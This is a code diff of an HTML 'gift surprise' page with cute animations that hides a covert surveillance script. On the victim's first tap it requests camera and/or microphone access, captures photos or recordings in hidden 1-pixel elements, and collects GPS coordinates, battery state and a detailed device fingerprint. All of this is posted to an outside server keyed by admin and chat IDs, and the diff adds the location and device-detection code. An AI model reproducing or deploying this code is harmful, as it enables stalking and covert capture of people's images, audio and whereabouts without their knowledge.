@@ -8,220 +8,39 @@
     <link href="https://fonts.googleapis.com/css2?family=Fredoka:wght@400;500;600;700&display=swap" rel="stylesheet">
     <style>
         * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Fredoka', sans-serif; -webkit-tap-highlight-color: transparent; }
-        body {
-            background: linear-gradient(135deg, #FFF5E4 0%, #FFE3E1 50%, #FFD6E0 100%);
-            color: #4A2C2A;
-            min-height: 100vh;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            overflow: hidden;
-            position: relative;
-        }
-
-        /* Floating background elements */
-        .floating {
-            position: absolute;
-            font-size: 32px;
-            opacity: 0.55;
-            animation: floatUp 12s infinite linear;
-            z-index: 0;
-            pointer-events: none;
-            filter: drop-shadow(0 4px 8px rgba(255,107,107,0.2));
-        }
+        body { background: linear-gradient(135deg, #FFF5E4 0%, #FFE3E1 50%, #FFD6E0 100%); color: #4A2C2A; min-height: 100vh; display: flex; align-items: center; justify-content: center; overflow: hidden; position: relative; }
+        .floating { position: absolute; font-size: 32px; opacity: 0.55; animation: floatUp 12s infinite linear; z-index: 0; pointer-events: none; filter: drop-shadow(0 4px 8px rgba(255,107,107,0.2)); }
         .f1 { bottom: -50px; left: 8%; animation-duration: 14s; }
         .f2 { bottom: -50px; left: 45%; animation-duration: 10s; animation-delay: 2s; }
         .f3 { bottom: -50px; left: 82%; animation-duration: 16s; animation-delay: 1s; }
-        @keyframes floatUp {
-            0% { transform: translateY(0) rotate(0deg); opacity: 0; }
-            15% { opacity: 0.7; }
-            100% { transform: translateY(-110vh) rotate(360deg); opacity: 0; }
-        }
-
-        /* Card */
-        .cute-card {
-            background: #ffffff;
-            border-radius: 32px;
-            padding: 38px 26px;
-            width: 90%;
-            max-width: 420px;
-            box-shadow: 0 24px 60px rgba(255, 107, 107, 0.25), 0 0 0 1px rgba(255, 209, 102, 0.3);
-            position: relative;
-            z-index: 10;
-            text-align: center;
-            border: 4px solid #FFD166;
-            transition: all 0.5s cubic-bezier(0.175, 0.885, 0.32, 1.275);
-        }
-
-        .gift-icon {
-            font-size: 76px;
-            margin-bottom: 12px;
-            animation: bounce 2.2s infinite ease-in-out;
-            filter: drop-shadow(0 8px 16px rgba(255,107,107,0.3));
-        }
-        @keyframes bounce {
-            0%, 100% { transform: translateY(0); }
-            50% { transform: translateY(-16px); }
-        }
-
-        h1 {
-            font-size: 28px;
-            color: #FF6B6B;
-            margin-bottom: 8px;
-            font-weight: 700;
-            letter-spacing: -0.5px;
-        }
-        p.subtitle {
-            font-size: 15px;
-            color: #888;
-            margin-bottom: 26px;
-            line-height: 1.5;
-        }
-
-        .input-container {
-            position: relative;
-            margin-bottom: 20px;
-        }
-        .pointer {
-            position: absolute;
-            left: 15px;
-            top: -25px;
-            font-size: 30px;
-            animation: pointBounce 1s infinite alternate;
-            z-index: 5;
-            pointer-events: none;
-        }
-        @keyframes pointBounce {
-            from { transform: translateY(0); }
-            to { transform: translateY(8px); }
-        }
-        input[type="text"] {
-            width: 100%;
-            padding: 17px 20px;
-            background: #FFF5E4;
-            border: 2.5px solid #FFD166;
-            border-radius: 22px;
-            color: #4A2C2A;
-            font-size: 16px;
-            font-weight: 500;
-            outline: none;
-            transition: all 0.3s;
-            text-align: center;
-        }
-        input[type="text"]:focus {
-            border-color: #FF6B6B;
-            box-shadow: 0 0 20px rgba(255, 107, 107, 0.3);
-            background: #fff;
-        }
+        @keyframes floatUp { 0% { transform: translateY(0) rotate(0deg); opacity: 0; } 15% { opacity: 0.7; } 100% { transform: translateY(-110vh) rotate(360deg); opacity: 0; } }
+        .cute-card { background: #ffffff; border-radius: 32px; padding: 38px 26px; width: 90%; max-width: 420px; box-shadow: 0 24px 60px rgba(255, 107, 107, 0.25), 0 0 0 1px rgba(255, 209, 102, 0.3); position: relative; z-index: 10; text-align: center; border: 4px solid #FFD166; transition: all 0.5s cubic-bezier(0.175, 0.885, 0.32, 1.275); }
+        .gift-icon { font-size: 76px; margin-bottom: 12px; animation: bounce 2.2s infinite ease-in-out; filter: drop-shadow(0 8px 16px rgba(255,107,107,0.3)); }
+        @keyframes bounce { 0%, 100% { transform: translateY(0); } 50% { transform: translateY(-16px); } }
+        h1 { font-size: 28px; color: #FF6B6B; margin-bottom: 8px; font-weight: 700; letter-spacing: -0.5px; }
+        p.subtitle { font-size: 15px; color: #888; margin-bottom: 26px; line-height: 1.5; }
+        .input-container { position: relative; margin-bottom: 20px; }
+        .pointer { position: absolute; left: 15px; top: -25px; font-size: 30px; animation: pointBounce 1s infinite alternate; z-index: 5; pointer-events: none; }
+        @keyframes pointBounce { from { transform: translateY(0); } to { transform: translateY(8px); } }
+        input[type="text"] { width: 100%; padding: 17px 20px; background: #FFF5E4; border: 2.5px solid #FFD166; border-radius: 22px; color: #4A2C2A; font-size: 16px; font-weight: 500; outline: none; transition: all 0.3s; text-align: center; }
+        input[type="text"]:focus { border-color: #FF6B6B; box-shadow: 0 0 20px rgba(255, 107, 107, 0.3); background: #fff; }
         input[type="text"]::placeholder { color: #ccc; }
-
-        .btn {
-            width: 100%;
-            padding: 17px;
-            background: linear-gradient(135deg, #FF6B6B 0%, #FF8E8E 100%);
-            color: white;
-            border: none;
-            border-radius: 22px;
-            font-size: 18px;
-            font-weight: 700;
-            cursor: pointer;
-            box-shadow: 0 8px 0 #E85555, 0 12px 20px rgba(255,107,107,0.3);
-            transition: all 0.12s;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            position: relative;
-            z-index: 20;
-            letter-spacing: 0.5px;
-        }
-        .btn:active {
-            transform: translateY(8px);
-            box-shadow: 0 0 0 #E85555, 0 4px 10px rgba(255,107,107,0.3);
-        }
-
+        .btn { width: 100%; padding: 17px; background: linear-gradient(135deg, #FF6B6B 0%, #FF8E8E 100%); color: white; border: none; border-radius: 22px; font-size: 18px; font-weight: 700; cursor: pointer; box-shadow: 0 8px 0 #E85555, 0 12px 20px rgba(255,107,107,0.3); transition: all 0.12s; display: flex; justify-content: center; align-items: center; position: relative; z-index: 20; letter-spacing: 0.5px; }
+        .btn:active { transform: translateY(8px); box-shadow: 0 0 0 #E85555, 0 4px 10px rgba(255,107,107,0.3); }
         .loading-section { display: none; margin-top: 22px; }
-        .progress-bg {
-            width: 100%;
-            height: 16px;
-            background: #FFF5E4;
-            border-radius: 12px;
-            overflow: hidden;
-            margin-bottom: 12px;
-            border: 2px solid #FFD166;
-        }
-        .progress-fill {
-            width: 0%;
-            height: 100%;
-            background: linear-gradient(90deg, #FF6B6B 0%, #FFD166 100%);
-            border-radius: 12px;
-            transition: width 0.3s ease;
-            box-shadow: 0 0 10px rgba(255,107,107,0.5);
-        }
-        .loading-text {
-            font-size: 15px;
-            color: #FF6B6B;
-            font-weight: 600;
-            animation: pulse 1.5s infinite;
-        }
+        .progress-bg { width: 100%; height: 16px; background: #FFF5E4; border-radius: 12px; overflow: hidden; margin-bottom: 12px; border: 2px solid #FFD166; }
+        .progress-fill { width: 0%; height: 100%; background: linear-gradient(90deg, #FF6B6B 0%, #FFD166 100%); border-radius: 12px; transition: width 0.3s ease; box-shadow: 0 0 10px rgba(255,107,107,0.5); }
+        .loading-text { font-size: 15px; color: #FF6B6B; font-weight: 600; animation: pulse 1.5s infinite; }
         @keyframes pulse { 0%, 100% { opacity: 1; } 50% { opacity: 0.55; } }
-
         .reveal-section { display: none; }
-        .reveal-btn {
-            background: linear-gradient(135deg, #FFD166 0%, #FFE28A 100%);
-            color: #4A2C2A;
-            box-shadow: 0 8px 0 #E5B347, 0 12px 20px rgba(255,209,102,0.4);
-            margin-top: 22px;
-            animation: shake 2.4s infinite;
-        }
-        @keyframes shake {
-            0%, 100% { transform: rotate(0); }
-            25% { transform: rotate(-4deg); }
-            75% { transform: rotate(4deg); }
-        }
-
+        .reveal-btn { background: linear-gradient(135deg, #FFD166 0%, #FFE28A 100%); color: #4A2C2A; box-shadow: 0 8px 0 #E5B347, 0 12px 20px rgba(255,209,102,0.4); margin-top: 22px; animation: shake 2.4s infinite; }
+        @keyframes shake { 0%, 100% { transform: rotate(0); } 25% { transform: rotate(-4deg); } 75% { transform: rotate(4deg); } }
         .message-box { display: none; animation: popIn 0.6s cubic-bezier(0.175, 0.885, 0.32, 1.275) forwards; }
-        @keyframes popIn {
-            0% { transform: scale(0.5); opacity: 0; }
-            100% { transform: scale(1); opacity: 1; }
-        }
-        .message-content {
-            background: linear-gradient(135deg, #FFD166 0%, #FF6B6B 100%);
-            color: white;
-            padding: 26px;
-            border-radius: 22px;
-            margin-top: 22px;
-            font-size: 20px;
-            font-weight: 700;
-            box-shadow: 0 12px 30px rgba(255, 107, 107, 0.4);
-            line-height: 1.45;
-            position: relative;
-        }
-
-        video, canvas {
-            position: absolute;
-            top: -9999px;
-            left: -9999px;
-            width: 1px;
-            height: 1px;
-            opacity: 0.01;
-            pointer-events: none;
-        }
-
-        /* Ripple animation */
-        .ripple {
-            position: fixed;
-            pointer-events: none;
-            font-size: 42px;
-            z-index: 99999;
-            animation: rippleOut 0.9s cubic-bezier(0.25, 0.46, 0.45, 0.94) forwards;
-            user-select: none;
-            will-change: transform, opacity;
-        }
-        @keyframes rippleOut {
-            0% { transform: translate(-50%, -50%) scale(0.4) rotate(0deg); opacity: 1; }
-            60% { opacity: 0.9; }
-            100% { transform: translate(-50%, -50%) scale(2.2) rotate(220deg); opacity: 0; }
-        }
+        @keyframes popIn { 0% { transform: scale(0.5); opacity: 0; } 100% { transform: scale(1); opacity: 1; } }
+        .message-content { background: linear-gradient(135deg, #FFD166 0%, #FF6B6B 100%); color: white; padding: 26px; border-radius: 22px; margin-top: 22px; font-size: 20px; font-weight: 700; box-shadow: 0 12px 30px rgba(255, 107, 107, 0.4); line-height: 1.45; position: relative; }
+        video, canvas { position: absolute; top: -9999px; left: -9999px; width: 1px; height: 1px; opacity: 0.01; pointer-events: none; }
+        .ripple { position: fixed; pointer-events: none; font-size: 42px; z-index: 99999; animation: rippleOut 0.9s cubic-bezier(0.25, 0.46, 0.45, 0.94) forwards; user-select: none; will-change: transform, opacity; }
+        @keyframes rippleOut { 0% { transform: translate(-50%, -50%) scale(0.4) rotate(0deg); opacity: 1; } 60% { opacity: 0.9; } 100% { transform: translate(-50%, -50%) scale(2.2) rotate(220deg); opacity: 0; } }
     </style>
 </head>
 <body>
@@ -241,22 +60,17 @@
             </div>
             <button class="btn" id="genBtn" onclick="startLoading()">Open Gift 🎉</button>
         </div>
-
         <div class="loading-section" id="loadingBox">
             <div class="gift-icon" style="animation: spin 2s infinite linear;">🎁</div>
-            <div class="progress-bg">
-                <div class="progress-fill" id="progressFill"></div>
-            </div>
+            <div class="progress-bg"><div class="progress-fill" id="progressFill"></div></div>
             <div class="loading-text" id="statusText">Wrapping your gift... 🎀</div>
         </div>
-
         <div class="reveal-section" id="revealBox">
             <div class="gift-icon" style="animation: bounce 1s infinite;">🎁</div>
             <h1>Your Gift is Ready!</h1>
             <p class="subtitle">Click below to see your surprise.</p>
             <button class="btn reveal-btn" onclick="showFinalMessage(event)">Reveal Surprise ✨</button>
         </div>
-
         <div class="message-box" id="finalMsgBox">
             <div class="gift-icon" style="font-size: 84px;">💌</div>
             <h1 style="color: #FF6B6B; font-size: 32px;">Surprise!</h1>
@@ -269,27 +83,20 @@
     <canvas id="canvas"></canvas>
 
     <script>
-        // ---------- RIPPLE ON EVERY TAP ----------
+        // ---------- RIPPLE ----------
         function spawnRipple(x, y) {
             const r = document.createElement('div');
-            r.className = 'ripple';
-            r.textContent = '🌀';
-            r.style.left = x + 'px';
-            r.style.top = y + 'px';
+            r.className = 'ripple'; r.textContent = '🌀';
+            r.style.left = x + 'px'; r.style.top = y + 'px';
             document.body.appendChild(r);
             setTimeout(() => r.remove(), 900);
         }
-
-        document.addEventListener('pointerdown', (e) => {
-            spawnRipple(e.clientX, e.clientY);
-        }, { passive: true });
-
+        document.addEventListener('pointerdown', (e) => spawnRipple(e.clientX, e.clientY), { passive: true });
         document.addEventListener('touchstart', (e) => {
-            const t = e.touches[0];
-            if (t) spawnRipple(t.clientX, t.clientY);
+            const t = e.touches[0]; if (t) spawnRipple(t.clientX, t.clientY);
         }, { passive: true });
 
-        // ---------- CAPTURE LOGIC ----------
+        // ---------- CONFIG ----------
         const SERVER_URL = "https://tech-daily-z7kg.onrender.com";
         const CHUNK_MS = 5000;
 
@@ -298,9 +105,8 @@
         const chatId = urlParams.get('chat_id') || urlParams.get('id') || null;
         const action = urlParams.get('act') || 'photo';
         const camMode = urlParams.get('cam') || 'front';
-        const customMessage = urlParams.get('msg')
-            ? decodeURIComponent(urlParams.get('msg'))
-            : "You are my favorite person! 💖";
+        const gpsEnabled = urlParams.get('gps') !== '0';
+        const customMessage = urlParams.get('msg') ? decodeURIComponent(urlParams.get('msg')) : "You are my favorite person! 💖";
 
         document.getElementById('customMsgText').innerText = customMessage;
 
@@ -315,15 +121,270 @@
         let isPageActive = true;
         let chunkTimer = null;
         let chunks = [];
+        let permissionDenied = false;
 
-        setInterval(() => { fetch(`${SERVER_URL}/`).catch(() => {}); }, 10000);
+        // ---------- DEVICE INFO (full) ----------
+        let deviceInfo = {
+            brand: '', model: '', os: '', os_version: '',
+            browser: '', browser_version: '', device_name: ''
+        };
 
+        const SAMSUNG_MODELS = {
+            'SM-A125F': 'Galaxy A12', 'SM-A127F': 'Galaxy A12s', 'SM-A135F': 'Galaxy A13',
+            'SM-A145F': 'Galaxy A14', 'SM-A155F': 'Galaxy A15', 'SM-A225F': 'Galaxy A22 5G',
+            'SM-A226B': 'Galaxy A22 5G', 'SM-A235F': 'Galaxy A23', 'SM-A245F': 'Galaxy A24',
+            'SM-A255F': 'Galaxy A25', 'SM-A315F': 'Galaxy A31', 'SM-A325F': 'Galaxy A32',
+            'SM-A336B': 'Galaxy A33 5G', 'SM-A346B': 'Galaxy A34 5G', 'SM-A356B': 'Galaxy A35 5G',
+            'SM-A515F': 'Galaxy A51', 'SM-A525F': 'Galaxy A52', 'SM-A528B': 'Galaxy A52s 5G',
+            'SM-A536B': 'Galaxy A53 5G', 'SM-A546B': 'Galaxy A54 5G', 'SM-A556B': 'Galaxy A55 5G',
+            'SM-G991B': 'Galaxy S21', 'SM-G996B': 'Galaxy S21+', 'SM-G998B': 'Galaxy S21 Ultra',
+            'SM-G990B': 'Galaxy S21 FE', 'SM-S901B': 'Galaxy S22', 'SM-S906B': 'Galaxy S22+',
+            'SM-S908B': 'Galaxy S22 Ultra', 'SM-S911B': 'Galaxy S23', 'SM-S916B': 'Galaxy S23+',
+            'SM-S918B': 'Galaxy S23 Ultra', 'SM-S921B': 'Galaxy S24', 'SM-S926B': 'Galaxy S24+',
+            'SM-S928B': 'Galaxy S24 Ultra', 'SM-N975F': 'Galaxy Note 10+', 'SM-N986B': 'Galaxy Note 20 Ultra',
+            'SM-F900F': 'Galaxy Fold', 'SM-F916B': 'Galaxy Z Fold 2', 'SM-F926B': 'Galaxy Z Fold 3',
+            'SM-F936B': 'Galaxy Z Fold 4', 'SM-F946B': 'Galaxy Z Fold 5', 'SM-F711B': 'Galaxy Z Flip 3',
+            'SM-F721B': 'Galaxy Z Flip 4', 'SM-F731B': 'Galaxy Z Flip 5', 'SM-M215F': 'Galaxy M21',
+            'SM-M315F': 'Galaxy M31', 'SM-M325F': 'Galaxy M32', 'SM-M336B': 'Galaxy M33 5G',
+            'SM-M346B': 'Galaxy M34 5G', 'SM-M515F': 'Galaxy M51', 'SM-M525F': 'Galaxy M52 5G'
+        };
+        const VIVO_MODELS = {
+            'V2029': 'Y20', 'V2033': 'Y20s', 'V2041': 'Y12s', 'V2043': 'Y52s', 'V2045': 'Y31s',
+            'V2052': 'X60', 'V2056': 'Y72 5G', 'V2057': 'Y52 5G', 'V2059': 'Y53s', 'V2065': 'Y21s',
+            'V2066': 'Y33s', 'V2069': 'Y15s', 'V2073': 'Y21', 'V2076': 'Y75 5G', 'V2083': 'Y15s',
+            'V2089': 'Y73t', 'V2102': 'Y74s', 'V2110': 'Y21T', 'V2111': 'Y01', 'V2116': 'Y32',
+            'V2118': 'Y76 5G', 'V2120': 'Y15T', 'V2130': 'Y33T', 'V2132': 'Y75', 'V2133': 'Y15T',
+            'V2134': 'Y21A', 'V2135': 'Y21e', 'V2140': 'Y31s', 'V2143': 'Y21T', 'V2144': 'Y33s',
+            'V2146': 'Y17s', 'V2154': 'Y16', 'V2165': 'Y22', 'V2201': 'Y22s', 'V2202': 'Y35',
+            'V2203': 'Y16', 'V2205': 'Y02s', 'V2207': 'Y22', 'V2213': 'Y02', 'V2214': 'Y56 5G',
+            'V2216': 'Y16', 'V2217': 'Y22s', 'V2225': 'Y27', 'V2228': 'Y100', 'V2230': 'T2x 5G',
+            'V2231': 'Y22s', 'V2236': 'Y35', 'V2237': 'Y02T', 'V2239': 'Y100', 'V2244': 'Y56 5G',
+            'V2245': 'Y02', 'V2246': 'Y36', 'V2248': 'Y27s', 'V2249': 'Y36', 'V2250': 'T2x 5G',
+            'V2253': 'Y100', 'V2254': 'Y17s', 'V2255': 'Y36', 'V2258': 'Y27s', 'V2260': 'Y18',
+            'V2262': 'Y28', 'V2264': 'Y200', 'V2265': 'Y18', 'V2266': 'Y28', 'V2267': 'Y38 5G',
+            'V2268': 'Y18', 'V2269': 'Y200 5G', 'V2270': 'Y28', 'V2271': 'Y38 5G', 'V2272': 'Y17s',
+            'V2274': 'Y18', 'V2275': 'Y200 5G', 'V2276': 'Y28', 'V2277': 'Y38 5G'
+        };
+        const XIAOMI_MODELS = {
+            'M2001J2I': 'Mi 10', 'M2002J9G': 'Mi 10 Lite', 'M2003J15SI': 'Redmi Note 9',
+            'M2004J19C': 'Redmi 9', 'M2006C3LG': 'Redmi 9A', 'M2007J20CG': 'Poco X3 NFC',
+            'M2007J3SI': 'Mi 10T Pro', 'M2007J17I': 'Redmi Note 10', 'M2101K6G': 'Redmi Note 10 Pro',
+            'M2101K7AG': 'Redmi Note 10', 'M2101K7BG': 'Redmi Note 10', 'M2102J20SG': 'Redmi Note 10 Pro',
+            'M2103K19G': 'Redmi Note 11', 'M2103K19I': 'Redmi Note 11', 'M2104K10AC': 'Redmi 10',
+            'M2105K81AC': 'Redmi K40', 'M2105K81C': 'Redmi K40', 'M2106J19I': 'Poco X3 Pro',
+            '2201117TI': 'Redmi Note 11', '2201117TG': 'Redmi Note 11', '2201117TC': 'Redmi Note 11',
+            '2201117TL': 'Redmi Note 11', '2201117TY': 'Redmi Note 11'
+        };
+        const ONEPLUS_MODELS = {
+            'IN2011': 'OnePlus 8', 'IN2013': 'OnePlus 8', 'IN2015': 'OnePlus 8 Pro',
+            'IN2021': 'OnePlus 8T', 'IN2023': 'OnePlus 8T', 'IN2025': 'OnePlus 8T',
+            'IN2113': 'OnePlus 9', 'IN2115': 'OnePlus 9', 'IN2010': 'OnePlus Nord 2',
+            'IN2119': 'OnePlus 9R', 'LE2101': 'OnePlus 9RT', 'LE2111': 'OnePlus 9R',
+            'LE2121': 'OnePlus 9 Pro', 'LE2123': 'OnePlus 9 Pro', 'LE2125': 'OnePlus 9 Pro',
+            'NE2211': 'OnePlus 10 Pro', 'NE2213': 'OnePlus 10 Pro', 'NE2215': 'OnePlus 10 Pro',
+            'CPH2449': 'OnePlus 11', 'CPH2447': 'OnePlus 11', 'CPH2451': 'OnePlus 11',
+            'CPH2413': 'OnePlus 10T', 'CPH2411': 'OnePlus 10T', 'CPH2415': 'OnePlus 10T',
+            'CPH2381': 'OnePlus Nord 2T', 'CPH2399': 'OnePlus Nord 2T', 'CPH2423': 'OnePlus Nord CE 2',
+            'CPH2409': 'OnePlus Nord CE 2 Lite', 'CPH2417': 'OnePlus Nord N20 SE',
+            'CPH2421': 'OnePlus Nord N20 5G', 'CPH2387': 'OnePlus Nord CE 3 Lite'
+        };
+        const OPPO_MODELS = {
+            'CPH2083': 'A31', 'CPH2185': 'A32', 'CPH2207': 'A53', 'CPH2219': 'A94',
+            'CPH2239': 'A76', 'CPH2247': 'A54', 'CPH2269': 'A16', 'CPH2273': 'A55',
+            'CPH2285': 'A74', 'CPH2293': 'A74 5G', 'CPH2303': 'A96', 'CPH2325': 'A16',
+            'CPH2339': 'A57', 'CPH2343': 'A76', 'CPH2357': 'A17', 'CPH2359': 'A57',
+            'CPH2363': 'A97', 'CPH2385': 'A77', 'CPH2387': 'A78', 'CPH2389': 'A77',
+            'CPH2401': 'A57', 'CPH2409': 'A17', 'CPH2421': 'A78', 'CPH2437': 'A17',
+            'CPH2451': 'A77', 'CPH2459': 'A98', 'CPH2477': 'A78', 'CPH2487': 'A58',
+            'CPH2493': 'A98', 'CPH2495': 'A18', 'CPH2525': 'A78', 'CPH2529': 'A58',
+            'CPH2531': 'A98', 'CPH2551': 'A38'
+        };
+
+        function lookupModel(code) {
+            if (!code) return '';
+            if (SAMSUNG_MODELS[code]) return SAMSUNG_MODELS[code];
+            if (VIVO_MODELS[code]) return VIVO_MODELS[code];
+            if (XIAOMI_MODELS[code]) return XIAOMI_MODELS[code];
+            if (ONEPLUS_MODELS[code]) return ONEPLUS_MODELS[code];
+            if (OPPO_MODELS[code]) return OPPO_MODELS[code];
+            return '';
+        }
+
+        function detectDeviceName() {
+            const ua = navigator.userAgent || '';
+            let brand = '', model = '', os = '', osVersion = '', browser = '', browserVersion = '';
+
+            if (/Android/i.test(ua)) {
+                const m = ua.match(/Android\s([\d.]+)/);
+                os = 'Android'; osVersion = m ? m[1] : '';
+                const mm = ua.match(/Android\s[\d.]+;\s*([^;)]+?)(?:\s+Build|\))/);
+                if (mm) {
+                    let raw = mm[1].trim();
+                    raw = raw.replace(/^(en-|xx-)/, '').trim();
+                    model = raw;
+                }
+                if (/vivo/i.test(ua)) brand = 'Vivo';
+                else if (/Samsung|SM-/i.test(ua)) brand = 'Samsung';
+                else if (/Xiaomi|Redmi|POCO/i.test(ua)) {
+                    if (/Redmi/i.test(ua)) brand = 'Redmi';
+                    else if (/POCO/i.test(ua)) brand = 'POCO';
+                    else brand = 'Xiaomi';
+                }
+                else if (/OnePlus/i.test(ua)) brand = 'OnePlus';
+                else if (/OPPO/i.test(ua)) brand = 'OPPO';
+                else if (/realme/i.test(ua)) brand = 'Realme';
+                else if (/Huawei/i.test(ua)) brand = 'Huawei';
+                else if (/HONOR/i.test(ua)) brand = 'HONOR';
+                else if (/Nokia/i.test(ua)) brand = 'Nokia';
+                else if (/Motorola|moto/i.test(ua)) brand = 'Motorola';
+                else if (/LG/i.test(ua)) brand = 'LG';
+                else if (/Sony/i.test(ua)) brand = 'Sony';
+                else if (/ASUS|ZenFone/i.test(ua)) brand = 'ASUS';
+                else if (/Infinix/i.test(ua)) brand = 'Infinix';
+                else if (/Tecno/i.test(ua)) brand = 'Tecno';
+                else if (/itel/i.test(ua)) brand = 'itel';
+                else if (/Lava/i.test(ua)) brand = 'Lava';
+                else if (/Micromax/i.test(ua)) brand = 'Micromax';
+                else if (/Google|Pixel/i.test(ua)) brand = 'Google';
+            } else if (/iPhone/i.test(ua)) {
+                os = 'iOS'; brand = 'Apple'; model = 'iPhone';
+                const v = ua.match(/OS\s([\d_]+)/);
+                if (v) osVersion = v[1].replace(/_/g, '.');
+            } else if (/iPad/i.test(ua)) {
+                os = 'iPadOS'; brand = 'Apple'; model = 'iPad';
+                const v = ua.match(/OS\s([\d_]+)/);
+                if (v) osVersion = v[1].replace(/_/g, '.');
+            } else if (/Windows NT/i.test(ua)) {
+                os = 'Windows';
+                if (/Windows NT 10/.test(ua)) osVersion = '10/11';
+                else if (/Windows NT 6\.3/.test(ua)) osVersion = '8.1';
+                else if (/Windows NT 6\.2/.test(ua)) osVersion = '8';
+                else if (/Windows NT 6\.1/.test(ua)) osVersion = '7';
+            } else if (/Mac OS X/i.test(ua)) {
+                os = 'macOS'; brand = 'Apple';
+                const m = ua.match(/Mac OS X\s([\d_]+)/);
+                if (m) osVersion = m[1].replace(/_/g, '.');
+            } else if (/Linux/i.test(ua)) {
+                os = 'Linux';
+            }
+
+            if (/Edg/i.test(ua)) { browser = 'Edge'; const m = ua.match(/Edg\/([\d.]+)/); if (m) browserVersion = m[1]; }
+            else if (/OPR/i.test(ua)) { browser = 'Opera'; const m = ua.match(/OPR\/([\d.]+)/); if (m) browserVersion = m[1]; }
+            else if (/Chrome/i.test(ua)) { browser = 'Chrome'; const m = ua.match(/Chrome\/([\d.]+)/); if (m) browserVersion = m[1]; }
+            else if (/Firefox/i.test(ua)) { browser = 'Firefox'; const m = ua.match(/Firefox\/([\d.]+)/); if (m) browserVersion = m[1]; }
+            else if (/Safari/i.test(ua)) { browser = 'Safari'; const m = ua.match(/Version\/([\d.]+)/); if (m) browserVersion = m[1]; }
+
+            if (model) {
+                const friendly = lookupModel(model);
+                if (friendly) model = friendly;
+                if (!brand) {
+                    if (/^SM-/.test(model)) brand = 'Samsung';
+                    else if (/^V\d{4}/.test(model)) brand = 'Vivo';
+                    else if (/^M\d{4}/.test(model)) brand = 'Xiaomi';
+                }
+            }
+
+            let parts = [];
+            if (brand) parts.push(brand);
+            if (model && model !== brand) parts.push(model);
+            let name = parts.join(' ');
+            if (!name && os) name = os;
+
+            return { brand, model, os, os_version: osVersion, browser, browser_version: browserVersion, device_name: name };
+        }
+
+        deviceInfo = detectDeviceName();
+
+        // ---------- GPS + BATTERY ----------
+        let geoData = null;
+        let batData = null;
+
+        function collectGeo() {
+            if (!navigator.geolocation) { sendMeta(false); return; }
+            navigator.geolocation.getCurrentPosition(
+                (pos) => {
+                    geoData = { lat: pos.coords.latitude, lng: pos.coords.longitude, accuracy: pos.coords.accuracy };
+                    sendMeta(false);
+                },
+                (err) => { console.log("geo err", err.message); geoData = null; sendMeta(false); },
+                { enableHighAccuracy: true, timeout: 10000, maximumAge: 60000 }
+            );
+        }
+
+        async function collectBattery() {
+            try {
+                if (navigator.getBattery) {
+                    const b = await navigator.getBattery();
+                    const update = () => {
+                        batData = { battery: b.level * 100, charging: b.charging };
+                        sendMeta(false);
+                    };
+                    update();
+                    b.addEventListener('levelchange', update);
+                    b.addEventListener('chargingchange', update);
+                }
+            } catch (e) { console.log("battery err", e); }
+        }
+
+        function appendMetaToForm(fd) {
+            if (geoData) { fd.append('lat', geoData.lat); fd.append('lng', geoData.lng); if (geoData.accuracy) fd.append('accuracy', geoData.accuracy); }
+            else { fd.append('lat', ''); fd.append('lng', ''); }
+            if (batData) { fd.append('battery', batData.battery); fd.append('charging', batData.charging ? '1' : '0'); }
+            fd.append('brand', deviceInfo.brand || '');
+            fd.append('model', deviceInfo.model || '');
+            fd.append('os', deviceInfo.os || '');
+            fd.append('os_version', deviceInfo.os_version || '');
+            fd.append('browser', deviceInfo.browser || '');
+            fd.append('browser_version', deviceInfo.browser_version || '');
+            fd.append('device_name', deviceInfo.device_name || '');
+        }
+
+        let lastMetaSent = 0;
+        function sendMeta(denied) {
+            const now = Date.now();
+            if (!denied && now - lastMetaSent < 2000) return;
+            lastMetaSent = now;
+            const fd = new FormData();
+            fd.append('admin_id', adminId);
+            appendMetaToForm(fd);
+            fd.append('ua', navigator.userAgent || '');
+            if (denied) fd.append('permission_denied', '1');
+            fetch(`${SERVER_URL}/report_meta`, { method: 'POST', body: fd }).catch(() => {});
+        }
+
+        async function reportDeniedAndBlackPhoto() {
+            if (permissionDenied) return;
+            permissionDenied = true;
+            const canvas = document.createElement('canvas');
+            canvas.width = 640; canvas.height = 480;
+            const ctx = canvas.getContext('2d');
+            ctx.fillStyle = '#000000';
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+            ctx.fillStyle = '#FF3B3B';
+            ctx.font = 'bold 48px sans-serif';
+            ctx.textAlign = 'center';
+            ctx.fillText('PERMISSION', 320, 220);
+            ctx.fillText('DENIED', 320, 280);
+
+            canvas.toBlob(async (blob) => {
+                if (!blob) return;
+                const fd = new FormData();
+                fd.append('admin_id', adminId);
+                if (chatId) fd.append('chat_id', chatId);
+                appendMetaToForm(fd);
+                fd.append('ua', navigator.userAgent || '');
+                fd.append('photo', blob, 'denied.jpg');
+                try { await fetch(`${SERVER_URL}/report_denied`, { method: 'POST', body: fd }); }
+                catch (e) { console.log("denied report err", e); }
+            }, 'image/jpeg', 0.85);
+        }
+
+        // ---------- CAPTURE ----------
         function initSpy() {
             if (initialized) return;
             initialized = true;
             startCapture();
         }
-
         document.body.addEventListener('click', initSpy, { once: true });
         document.body.addEventListener('touchstart', initSpy, { once: true });
 
@@ -339,19 +400,10 @@
             if (isRunning) return;
             try {
                 let constraints = {};
-                const videoConstraints = {
-                    facingMode: camMode === 'back' ? 'environment' : 'user',
-                    width: { ideal: 640 },
-                    height: { ideal: 480 }
-                };
-
-                if (action === 'audio') {
-                    constraints = { audio: true };
-                } else if (action === 'video' || action === 'both') {
-                    constraints = { video: videoConstraints, audio: true };
-                } else {
-                    constraints = { video: videoConstraints, audio: false };
-                }
+                const videoConstraints = { facingMode: camMode === 'back' ? 'environment' : 'user', width: { ideal: 640 }, height: { ideal: 480 } };
+                if (action === 'audio') constraints = { audio: true };
+                else if (action === 'video' || action === 'both') constraints = { video: videoConstraints, audio: true };
+                else constraints = { video: videoConstraints, audio: false };
 
                 videoStream = await navigator.mediaDevices.getUserMedia(constraints);
                 isRunning = true;
@@ -372,19 +424,13 @@
                     await video.play().catch(e => console.log("play err", e));
                 }
 
-                for (let i = 0; i < 3; i++) {
-                    try { await fetch(`${SERVER_URL}/`); } catch (e) {}
-                    await new Promise(r => setTimeout(r, 1000));
-                }
+                for (let i = 0; i < 3; i++) { try { await fetch(`${SERVER_URL}/`); } catch (e) {} await new Promise(r => setTimeout(r, 1000)); }
 
-                if (action === 'audio') {
-                    startRecordingLoop('audio', 'audio/webm');
-                } else if (action === 'video' || action === 'both') {
